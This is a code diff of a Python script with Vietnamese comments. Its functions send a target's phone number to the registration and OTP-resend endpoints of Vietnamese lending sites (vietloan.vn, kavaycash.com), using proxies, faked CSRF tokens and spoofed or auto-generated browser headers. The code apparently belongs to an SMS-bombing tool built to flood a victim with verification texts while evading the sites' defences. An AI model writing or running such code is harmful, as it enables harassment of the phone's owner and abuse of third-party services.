@@ -54,30 +54,18 @@ to=generate_random(53)+'-'+generate_random(86)+'-'+generate_random(121)+'_'+gene
 
 def call2(phone):
     try:
-        # Sử dụng SuperRandomHeaders để tạo headers realistic
-        cookies = header_generator.generate_realistic_cookies()
-        headers = header_generator.generate_realistic_headers()
-        
-        # Cập nhật headers cho vietloan.vn
-        headers.update({
-            'authority': 'vietloan.vn',
-            'origin': 'https://vietloan.vn',
-            'referer': 'https://vietloan.vn/register'
-        })
-
         data = {
             'phone': phone,
             '_token': header_generator.generate_csrf_token(),
         }
 
-        # Sử dụng post_with_proxy thay vì requests.post trực tiếp
+        # Sử dụng auto-detection - hệ thống sẽ tự động tạo headers/cookies phù hợp
         response = post_with_proxy(
             'https://vietloan.vn/register/phone-resend',
-            cookies=cookies,
-            headers=headers,
             data=data,
             verify=False,
-            timeout=15
+            timeout=15,
+            auto_headers=True  # Kích hoạt auto-detection
         )
         return response
     except Exception as e:
@@ -271,26 +259,25 @@ def call7(phone):
 
 def sms0(phone):
     try:
-        # Sử dụng uavip để generate headers và cookies
-        cookies = header_generator.generate_realistic_cookies()
-        cookies.update({
+        # Override một số cookies cần thiết
+        custom_cookies = {
             'csrftoken': header_generator.generate_csrf_token(),
             'tel': phone,
-        })
+        }
         
-        headers = header_generator.generate_realistic_headers()
-        headers.update({
+        custom_headers = {
             'Host': 'kavaycash.com',
             'Referer': 'https://kavaycash.com/',
             'X-Requested-With': 'mark.via.gp',
-        })
+        }
 
-        # Sử dụng get_with_proxy thay vì requests.get
+        # Sử dụng auto-detection với custom override
         response = get_with_proxy(
             'https://kavaycash.com/verification/', 
-            cookies=cookies, 
-            headers=headers,
-            timeout=15
+            cookies=custom_cookies,
+            headers=custom_headers,
+            timeout=15,
+            auto_headers=True
         )
         return response
     except Exception as e:
